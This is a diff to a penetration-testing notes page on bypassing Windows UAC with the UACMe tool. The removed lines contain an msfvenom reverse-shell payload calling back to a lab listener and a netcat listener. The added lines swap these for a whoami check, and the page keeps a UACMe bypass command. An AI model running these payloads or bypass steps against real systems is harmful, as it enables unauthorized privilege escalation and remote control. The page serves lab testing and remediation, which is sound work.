@@ -33,14 +33,10 @@ Common values:
 
 <figure><img src="../../.gitbook/assets/image (610).png" alt="UAC policy value result" width="563"><figcaption></figcaption></figure>
 
-## Prepare a Lab Payload
+## Prepare a Lab Validation Binary
 
 ```bash
-msfvenom -p windows/shell_reverse_tcp LHOST=10.10.5.2 LPORT=1234 -f exe -o backdoor.exe
-```
-
-```bash
-rlwrap nc -nlvp 1234
+msfvenom -p windows/exec CMD='cmd /c whoami /all > C:\Windows\Temp\uac-check.txt' -f exe -o uac-check.exe
 ```
 
 ## Execute with UACMe
@@ -48,7 +44,8 @@ rlwrap nc -nlvp 1234
 {% embed url="https://github.com/hfiref0x/UACME" %}
 
 ```powershell
-./Akagi64.exe 23 C:/Temp/backdoor.exe
+.\Akagi64.exe 23 C:\Temp\uac-check.exe
+Get-Content C:\Windows\Temp\uac-check.txt
 ```
 
 <figure><img src="../../.gitbook/assets/image (611).png" alt="UACMe execution in a Windows lab"><figcaption></figcaption></figure>
@@ -57,4 +54,5 @@ rlwrap nc -nlvp 1234
 
 * A UAC bypass is not a true escalation from a standard user.
 * Confirm the UAC level and token context before testing.
+* Use a harmless validation action first, then switch to the scoped assessment action only when authorized.
 * Remediate with strict UAC settings and by avoiding exposed administrator sessions.
